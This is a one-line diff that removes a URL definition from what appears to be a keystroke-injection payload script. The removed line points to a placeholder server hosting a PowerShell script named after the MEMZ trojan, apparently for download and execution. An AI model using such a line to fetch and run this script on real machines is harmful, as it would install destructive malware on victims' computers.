@@ -1,1 +1,0 @@
-DEFINE #SCRIPTURL https://yourserver.com/rawfile/Powershell-MEMZ.ps1
